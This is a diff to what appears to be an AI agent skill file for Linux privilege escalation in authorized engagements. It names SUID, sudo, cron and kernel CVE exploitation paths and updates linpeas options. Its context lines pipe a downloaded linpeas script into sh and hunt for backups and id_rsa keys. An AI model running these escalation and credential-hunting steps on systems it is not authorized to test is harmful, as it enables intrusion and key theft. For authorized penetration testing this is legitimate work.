@@ -1,7 +1,7 @@
 ---
 name: godmode-linux-privesc
 description: "Linux/Unix local privilege escalation for authorized engagements: enumerate and exploit SUID/SGID binaries, file capabilities, sudo misconfigurations (GTFOBins), writable cron jobs and systemd units, PATH hijacking, weak service/socket permissions, NFS no_root_squash, readable shadow/backups, and kernel exploits (PwnKit CVE-2021-4034, DirtyPipe CVE-2022-0847, Looney Tunables CVE-2023-4911, GameOver(lay) CVE-2023-2640/32629, nf_tables CVE-2024-1086) plus container-to-host escapes. Covers automated enumeration (linpeas, pspy, LinEnum) and manual triage. Load when you have a low-priv shell on Linux and need root, or are triaging a suspected local-privesc path."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: privesc
 surface: "Linux / Unix host (local privilege escalation)"
@@ -133,7 +133,7 @@ A low-privilege shell on Linux is rarely the end state. Root almost always exist
 # linpeas — the standard. Pipe from memory to avoid touching disk where possible.
 curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
 # quieter / targeted modes
-./linpeas.sh -o SysI,Devs,AvaSoft,ProCronSrvcsTmrsSocks,Interesting  # select sections
+./linpeas.sh -o system_information,procs_crons_timers_srvcs_sockets,software_information,interesting_files  # select sections
 # alternatives when linpeas is flagged
 ./LinEnum.sh -t ; ./lse.sh -l1
 # kernel CVE matcher (treat output as hints, verify before running anything)
@@ -293,7 +293,7 @@ cat /var/backups/* 2>/dev/null ; find / -name 'id_rsa' 2>/dev/null
 
 ## Command Arsenal
 
-The curated commands above cover the common path. The **full, copy-paste arsenal** — quiet orientation one-liners, every SUID/sudo/capability/cron/PATH/NFS/writable-service primitive with its GTFOBins escape, credential hunting, and the config-first vs kernel-exploit decision set — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it when you need the exhaustive set for a specific primitive. Always prefer a config/misconfig path over a kernel exploit on production hosts, and verify every kernel CVE against the distro security tracker before firing.
+The curated commands above cover the common path. The **full, copy-paste arsenal** — quiet orientation one-liners, every SUID/sudo/capability/cron/PATH/NFS/writable-service primitive with its GTFOBins escape, credential hunting, and the config-first vs kernel-exploit decision set — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it when you need the full set for a specific primitive. Always prefer a config/misconfig path over a kernel exploit on production hosts, and verify every kernel CVE against the distro security tracker before firing.
 
 ---
 
